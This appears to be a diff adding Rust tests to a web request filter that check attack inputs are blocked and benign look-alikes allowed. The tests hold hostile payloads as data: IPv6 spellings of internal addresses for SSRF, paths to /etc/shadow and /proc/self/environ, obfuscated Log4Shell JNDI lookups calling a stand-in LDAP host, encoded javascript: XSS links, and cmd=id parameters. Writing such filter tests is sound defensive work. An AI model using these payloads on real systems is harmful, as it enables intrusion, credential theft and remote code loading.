@@ -306,3 +306,101 @@ fn f16_payload_in_a_second_duplicate_header() {
         "repeated accept",
     );
 }
+
+#[test]
+fn f17_ipv6_spellings_of_internal_addresses() {
+    let prog = program();
+    for url in [
+        "http://[::ffff:7f00:1]:8080/admin",
+        "http://[::ffff:a00:5]/",
+        "http://[0:0:0:0:0:ffff:127.0.0.1]/",
+        "http://[0000::1]/",
+    ] {
+        assert_blocked(&post(&prog, FORM, &format!("url={url}")), url);
+    }
+    assert_allowed(
+        &post(&prog, FORM, "url=https://[2606:4700:4700::1111]/dns-query"),
+        "public ipv6",
+    );
+}
+
+#[test]
+fn f18_sensitive_paths_with_dot_and_double_slash() {
+    let prog = program();
+    for p in ["/etc//passwd", "/proc/./self/environ", "/etc/./shadow"] {
+        assert_blocked(&get(&prog, &format!("/read?file={p}")), p);
+    }
+    assert_allowed(
+        &get(&prog, "/read?file=/var/www/uploads/report.pdf"),
+        "ordinary path",
+    );
+}
+
+#[test]
+fn f19_log4shell_in_any_header_and_obfuscated_body() {
+    let prog = program();
+    assert_blocked(
+        &get_with_headers(&prog, &[("x-api-version", "${jndi:ldap://x.example/a}")]),
+        "jndi in an arbitrary header",
+    );
+    assert_blocked(
+        &get_with_headers(
+            &prog,
+            &[("x-forwarded-host", "${${::-j}${::-n}di:ldap://x.example/a}")],
+        ),
+        "nested lookup in an arbitrary header",
+    );
+    assert_blocked(
+        &post(
+            &prog,
+            JSON,
+            r#"{"q":"${${lower:j}ndi:ldap://x.example/a}"}"#,
+        ),
+        "nested lookup in a json body",
+    );
+    assert_allowed(
+        &post(&prog, JSON, r#"{"code":"const s = `${a ? `${b}` : c}`;"}"#),
+        "javascript template literal",
+    );
+    assert_allowed(
+        &get_with_headers(
+            &prog,
+            &[
+                ("x-request-id", "abc-123"),
+                ("accept-language", "fr-FR,fr;q=0.9"),
+            ],
+        ),
+        "ordinary headers",
+    );
+}
+
+#[test]
+fn f26_javascript_url_with_tab_or_entities() {
+    let prog = program();
+    for q in [
+        "%3Ca%20href%3D%22java%09script%3Aalert(document.domain)%22%3Eclick",
+        "%3Ca%20href%3D%22java%26%239%3Bscript%3Aalert(1)%22%3Eclick",
+        "%3Ca%20href%3D%22%26%23106avascript%3Aalert(1)%22%3Eclick",
+        "%3Ca%20href%3D%22%26%23x0000006a%3Bavascript%3Aalert(1)%22%3Eclick",
+    ] {
+        assert_blocked(&get(&prog, &format!("/s?q={q}")), q);
+    }
+    assert_allowed(&get(&prog, "/s?q=java%20and%20scripting%20tips"), "prose");
+}
+
+#[test]
+fn f27_param_names_are_decoded_and_duplicates_kept() {
+    let prog = program();
+    assert_blocked(
+        &get(&prog, "/upload.php?%63md=id"),
+        "encoded parameter name",
+    );
+    assert_blocked(
+        &get(&prog, "/upload.php?cmd=&cmd=id"),
+        "empty first duplicate",
+    );
+    assert_allowed(
+        &get(&prog, "/index.php?page=2&sort=name"),
+        "ordinary php query",
+    );
+}
